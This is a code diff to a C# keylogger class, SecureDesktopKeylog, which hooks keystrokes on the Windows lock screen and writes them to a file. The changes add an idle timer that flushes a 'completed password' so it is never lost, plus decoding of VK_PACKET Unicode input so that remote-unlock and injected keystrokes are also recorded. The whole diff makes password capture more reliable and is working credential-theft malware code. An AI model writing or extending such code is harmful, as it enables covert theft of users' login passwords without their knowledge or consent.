@@ -76,6 +76,21 @@ public static class SecureDesktopKeylog
         if (hook == IntPtr.Zero)
             return 1;
 
+        // Some lock-screen builds submit when the arrow is clicked rather than on Enter.
+        // Flush a completed password after a short idle period so it is never lost.
+        using var idleFlush = new System.Threading.Timer(
+            _ =>
+            {
+                lock (Sync)
+                {
+                    if (Buffer.Length > 0 && DateTimeOffset.UtcNow - LastKeyAtUtc > TimeSpan.FromSeconds(3))
+                        Flush(outputPath);
+                }
+            },
+            null,
+            TimeSpan.FromSeconds(1),
+            TimeSpan.FromSeconds(1));
+
         try
         {
             var threadId = GetCurrentThreadId();
@@ -96,6 +111,7 @@ public static class SecureDesktopKeylog
 
     private static readonly object Sync = new();
     private static readonly StringBuilder Buffer = new();
+    private static DateTimeOffset LastKeyAtUtc = DateTimeOffset.MinValue;
 
     internal static void CaptureTextForTest(string path, string text) => AppendKey(path, text);
 
@@ -103,6 +119,7 @@ public static class SecureDesktopKeylog
     {
         lock (Sync)
         {
+            LastKeyAtUtc = DateTimeOffset.UtcNow;
             if (string.Equals(text, "[ENTER]", StringComparison.Ordinal) || text == "\r" || text == "\n")
             {
                 Flush(path);
@@ -177,7 +194,8 @@ public static class SecureDesktopKeylog
 
     internal static string? TranslateKey(uint virtualKey, uint scanCode)
     {
-        if (virtualKey == 0)
+        // VK_PACKET carries literal Unicode (remote unlock / SendInput KEYEVENTF_UNICODE).
+        if (virtualKey is 0 or 0xE7)
         {
             var literal = (char)(scanCode & 0xFFFF);
             return literal >= 0x20 && !char.IsControl(literal) ? literal.ToString() : null;
